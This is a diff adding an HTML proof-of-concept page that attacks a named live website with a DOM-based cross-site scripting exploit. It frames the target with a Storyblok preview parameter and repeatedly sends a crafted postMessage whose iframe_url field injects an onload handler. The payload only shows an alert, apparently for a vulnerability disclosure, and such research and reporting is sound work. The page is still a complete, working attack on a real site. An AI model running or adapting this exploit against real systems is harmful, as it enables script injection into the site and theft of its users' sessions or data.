@@ -1,0 +1,30 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>PoC - prisma.truelayer.com DOM XSS via Storyblok bridge</title></head>
+<body style="font-family:sans-serif">
+<h3>PoC: unauthenticated DOM XSS on prisma.truelayer.com</h3>
+<p>This page is cross-origin. It frames the target with <code>?_storyblok=1</code> and sends one postMessage.</p>
+<iframe id="t" src="https://prisma.truelayer.com/ui/components/banner/?_storyblok=1" width="900" height="400"></iframe>
+<script>
+const payload = {
+  action: 'input',
+  story: {
+    uuid: 'zq-poc-1',
+    content: {
+      _uid: 'zq-blok-1',
+      component: 'docs_image',
+      fill: 'fit',
+      iframe: true,
+      iframe_url: 'x onload=alert(document.domain)',
+      alt_image: { filename: 'https://truelayer.com/favicon.svg', alt: 'zq' }
+    }
+  }
+};
+const f = document.getElementById('t');
+let n = 0;
+const iv = setInterval(() => {
+  n++;
+  try { f.contentWindow.postMessage(payload, '*'); } catch (e) {}
+  if (n > 40) clearInterval(iv);
+}, 400);
+</script>
+</body></html>
